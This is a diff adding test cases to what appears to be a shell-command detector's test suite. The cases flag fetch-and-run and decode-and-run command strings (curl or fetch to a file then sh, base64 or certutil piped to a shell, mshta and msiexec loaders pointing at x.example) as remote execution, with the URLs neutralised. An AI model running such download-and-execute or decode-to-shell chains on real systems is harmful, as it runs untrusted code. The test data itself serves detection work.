@@ -396,6 +396,15 @@ _PAD = "a" * 600
         ('curl -o a [inert] ; env -u Y X="' + "b " * 300 + '" ./a', "remote_execution"),
         ('curl -o a [inert] ; ! X="' + "b " * 300 + '" ./a', "remote_execution"),
         ("curl -o a [inert] ; env " + "-i " * 12 + "./a", "remote_execution"),
+        # fetch behind a prefix, and an unspaced & before a long assignment.
+        ("sudo fetch -o t [inert] && sh t", "remote_execution"),
+        ("env A=1 fetch -o t [inert] && sh t", "remote_execution"),
+        ("/usr/bin/fetch -o t [inert] && sh t", "remote_execution"),
+        ("$ fetch -o t [inert] && sh t", "remote_execution"),
+        ("if true; then fetch -o t [inert]; fi; sh t", "remote_execution"),
+        ('curl -o a [inert]&&X="' + "b " * 300 + '" ./a', "remote_execution"),
+        ('curl -o a [inert]&X="' + "b " * 300 + '" ./a', "remote_execution"),
+        ("fetch p'a;b'c -o t [inert] && sh t", "remote_execution"),
         # Loaders with an .exe suffix or many options before the URL.
         ("mshta.exe http://x.example/a.hta", "remote_execution"),
         ("msiexec.exe /i http://x.example/a.msi", "remote_execution"),
@@ -496,6 +505,8 @@ def test_fail_closed_forms(text, reason):
         # A redirect's & does not end the command, and output to a file counts.
         "base64 p. 2>&1 -d | sh",
         "base64 p. &>/dev/null -d | sh",
+        "base64 p'a;b'c -d | sh",
+        "certutil p'a;b'c -decode p.b64 run.cmd & run.cmd",
         "xxd " + "-c 4 " * 20 + "-r p | bash",
         "certutil " + "-f " * 20 + "-decode p.b64 run.cmd & run.cmd",
         # A quoted parenthesis does not end the substitution early.
